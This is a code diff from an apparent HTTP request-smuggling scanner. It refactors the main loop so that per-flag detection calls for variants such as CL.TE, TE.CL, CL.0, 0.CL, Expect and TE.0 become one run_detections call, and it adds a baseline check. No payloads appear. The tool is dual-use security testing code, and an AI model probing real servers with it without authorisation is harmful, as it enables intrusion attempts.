@@ -928,26 +1360,9 @@ if __name__ == "__main__":
                     print_and_save_to_file(f"{GREEN}[>]{RESET} Testing endpoint: {BLUE}/{endpoint}{RESET}")
                     if not health_check(host):
                         continue
+                    baseline_check(host)
                     trace(host, user_agent)
-                    if args.clte:
-                        run_with_methods(detect_clte, host, user_agent)
-                    if args.tecl:
-                        run_with_methods(detect_tecl, host, user_agent)
-                    if args.CL0:
-                        run_with_methods(detect_cl0, host, user_agent, endpoint)
-                    if args._0CL:
-                        run_with_methods(_0CL_detection, host, user_agent, endpoint)
-                    if args.expect:
-                        run_with_methods(detect_expect, host, user_agent, endpoint)
-                    if args.te0:
-                        run_with_methods(detect_te0, host, user_agent, endpoint)
-                    if args.all:
-                        run_with_methods(detect_clte, host, user_agent)
-                        run_with_methods(detect_tecl, host, user_agent)
-                        run_with_methods(detect_cl0, host, user_agent, endpoint)
-                        run_with_methods(_0CL_detection, host, user_agent, endpoint)
-                        run_with_methods(detect_expect, host, user_agent, endpoint)
-                        run_with_methods(detect_te0, host, user_agent, endpoint)
+                    run_detections(args, host, endpoint, user_agent)
             except TimeoutError:
                 print_and_save_to_file(f"{GREEN}[+]{RESET} Timeout: {host}")
                 continue
